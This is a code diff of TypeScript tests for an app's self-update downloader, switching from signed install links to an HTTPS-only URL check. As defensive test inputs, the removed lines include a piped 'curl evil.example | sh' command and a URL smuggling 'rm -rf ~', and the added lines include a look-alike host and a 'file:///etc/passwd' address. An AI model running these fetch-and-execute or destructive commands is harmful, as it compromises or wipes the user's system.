@@ -15,16 +15,10 @@ import { execFileSync } from 'node:child_process'
 import { createHash } from 'node:crypto'
 import {
   backUp,
-  packageUrl,
+  safePackageUrl,
   selfUpdateEnabled,
   selfUpdater,
 } from './self-update'
-
-const LINK = `1800000000000.${'a'.repeat(43)}`
-const COMMAND = {
-  command: `curl -fsSL "https://steerloom.app/api/hosted/install.sh?t=${LINK}&u=1" | sh`,
-  windowsCommand: `irm "https://steerloom.app/api/hosted/install.ps1?t=${LINK}&u=1" | iex`,
-}
 
 let home = ''
 let appDir = ''
@@ -41,21 +35,16 @@ beforeEach(() => {
 })
 afterEach(() => rmSync(home, { recursive: true, force: true }))
 
-it('downloads only from the site, with the link it signed', () => {
-  expect(packageUrl('https://steerloom.app', COMMAND)).toBe(
-    `https://steerloom.app/api/hosted/download/local?t=${LINK}&u=1`,
-  )
-  // A tampered answer has no link to use, and no other address is taken.
+it('downloads only over HTTPS, or plain http from this computer in tests', () => {
   expect(
-    packageUrl('https://steerloom.app', {
-      command: 'curl https://evil.example/x.sh | sh',
-      windowsCommand: '',
-    }),
-  ).toBeNull()
-  expect(packageUrl('https://x"; rm -rf ~; "', COMMAND)).toBeNull()
-  // Plain http could be swapped on the way: only a test site on this computer.
-  expect(packageUrl('http://steerloom.app', COMMAND)).toBeNull()
-  expect(packageUrl('http://127.0.0.1:5173', COMMAND)).not.toBeNull()
+    safePackageUrl('https://github.com/x/releases/download/v1/p.tar.gz'),
+  ).toBe(true)
+  expect(safePackageUrl('http://github.com/x/p.tar.gz')).toBe(false)
+  expect(
+    safePackageUrl('http://127.0.0.1:5392/releases/download/v1/p.tar.gz'),
+  ).toBe(true)
+  expect(safePackageUrl('http://127.0.0.1.evil.example/p.tar.gz')).toBe(false)
+  expect(safePackageUrl('file:///etc/passwd')).toBe(false)
 })
 
 it('copies the data and settings first, and keeps the three newest copies', () => {
@@ -100,8 +89,11 @@ function makePackage(version: string): Buffer {
   ])
   return readFileSync(archive)
 }
+const URL_OF = (version: string) =>
+  `https://github.com/Marto-Aleks/steerloom/releases/download/v${version}/steerloom-local.tar.gz`
 const infoOf = (version: string, archive: Buffer) => ({
   version,
+  url: URL_OF(version),
   sha256: createHash('sha256').update(archive).digest('hex'),
   bytes: archive.length,
 })
@@ -113,7 +105,6 @@ it('copies the data first, then downloads, checks and unpacks the new version', 
     appDir,
     dataDir,
     latest: async () => infoOf('2026.12.1', archive),
-    command: async () => COMMAND,
     request: async (url) => {
       asked.push(url)
       return {
@@ -127,9 +118,7 @@ it('copies the data first, then downloads, checks and unpacks the new version', 
   // A second click while it runs joins the first.
   expect(updater.start()).toBe(first)
   expect(await first).toMatchObject({ started: true, version: '2026.12.1' })
-  expect(asked).toEqual([
-    `https://steerloom.app/api/hosted/download/local?t=${LINK}&u=1`,
-  ])
+  expect(asked).toEqual([URL_OF('2026.12.1')])
   expect(readdirSync(resolve(home, 'backups'))).toEqual([
     'before-update-20261112T170000',
   ])
@@ -150,7 +139,6 @@ it('stages nothing when the download is not the package the site published', asy
     appDir,
     dataDir,
     latest: async () => infoOf('2026.12.1', archive),
-    command: async () => COMMAND,
     request: async () => ({
       ok: true,
       arrayBuffer: async () => new Uint8Array(other).buffer,
@@ -163,12 +151,11 @@ it('stages nothing when the download is not the package the site published', asy
   expect(existsSync(resolve(home, 'updates', 'pending.json'))).toBe(false)
 })
 
-it('does not update when current, without a link, or when the copy fails', async () => {
+it('does not update when current, from an unsafe address, or when the copy fails', async () => {
   const archive = makePackage('2026.12.1')
   const base = {
     appDir,
     dataDir,
-    command: async () => COMMAND,
     request: async () => ({
       ok: true,
       arrayBuffer: async () => new Uint8Array(archive).buffer,
@@ -180,10 +167,12 @@ it('does not update when current, without a link, or when the copy fails', async
   expect(
     await selfUpdater({
       ...base,
-      latest: async () => infoOf('2026.12.1', archive),
-      command: async () => null,
+      latest: async () => ({
+        ...infoOf('2026.12.1', archive),
+        url: 'http://github.com/x.tar.gz',
+      }),
     }).start(),
-  ).toMatchObject({ started: false, reason: 'link' })
+  ).toMatchObject({ started: false, reason: 'address' })
   // The backups folder cannot be created: nothing is downloaded.
   writeFileSync(resolve(home, 'backups'), 'not a folder')
   expect(
